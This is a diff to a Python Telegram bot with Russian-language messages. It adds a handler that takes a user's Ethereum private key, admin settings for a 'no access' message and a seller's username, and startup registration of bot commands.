+            await message.answer("❌ Это не ID. Отправь число.")
+        return
+
+    if pending == "user_key":
+        with STATE_LOCK:
+            us = USER_SETTINGS.get(uid) or {}
+            if us.get("key_admin"):
+                clear_pending(uid)
+                await message.answer("❌ Ключ установлен администратором, изменить нельзя.")
+                return
+        if not re.fullmatch(r"0x[a-fA-F0-9]{64}", text):
+            await message.answer("❌ Неверный формат ключа. Нужно `0x` + 64 hex-символа.")
+            return
+        try:
+            derived = Account.from_key(text).address
+        except Exception as e:
+            await message.answer(f"❌ Неверный ключ: {e}")
+            return
+        with STATE_LOCK:
+            us = USER_SETTINGS.setdefault(uid, _empty_user_settings())
+            us["key"] = text
+            us["key_admin"] = False
+            save_data()
+        clear_pending(uid)
+        try:
+            await message.delete()
+        except Exception:
+            pass
+        await message.answer(
+            f"✅ Твой ключ оператора сохранён.\nАдрес оператора: `{derived}`",
             parse_mode="Markdown",
             reply_markup=main_kb(uid),
         )
@@ -1403,6 +1975,36 @@ async def admin_input(message: types.Message):
         )
         return
 
+    if pending == "noaccess_text":
+        with STATE_LOCK:
+            if text == "-":
+                CONFIG["noaccess_text"] = ""
+            else:
+                CONFIG["noaccess_text"] = text
+            save_data()
+        clear_pending(uid)
+        await message.answer(
+            "✅ Текст без доступа обновлён.",
+            parse_mode="Markdown",
+            reply_markup=main_kb(uid),
+        )
+        return
+
+    if pending == "noaccess_seller":
+        if not re.fullmatch(r"@?[A-Za-z0-9_]{4,32}", text):
+            await message.answer("❌ Неверный username. Пример: `prosto_loki`")
+            return
+        with STATE_LOCK:
+            CONFIG["noaccess_seller"] = text.lstrip("@")
+            save_data()
+        clear_pending(uid)
+        await message.answer(
+            f"✅ Аккаунт продавца: `@{CONFIG['noaccess_seller']}`",
+            parse_mode="Markdown",
+            reply_markup=main_kb(uid),
+        )
+        return
+
     if pending == "collection":
         parts = text.split()
         if len(parts) < 2 or parts[0] not in KNOWN_COLLECTIONS:
@@ -1440,10 +2042,27 @@ async def admin_input(message: types.Message):
         return
 
 
+BOT_COMMANDS = [
+    BotCommand(command="start", description="Запуск и панель"),
+    BotCommand(command="wallet", description="Кошелёк получателя"),
+    BotCommand(command="help", description="Справка"),
+    BotCommand(command="users", description="Список пользователей (админ)"),
+]
+
+
+async def _set_commands():
+    try:
+        await bot.set_my_commands(BOT_COMMANDS)
+        log.info("bot commands set")
+    except Exception as e:
+        log.warning("set_my_commands failed: %s", e)
+
+
 def run_bot():
     loop = asyncio.new_event_loop()
     asyncio.set_event_loop(loop)
     try:
+        loop.run_until_complete(_set_commands())
         loop.run_until_complete(dp.start_polling(bot, handle_signals=False))
     finally:
         try:
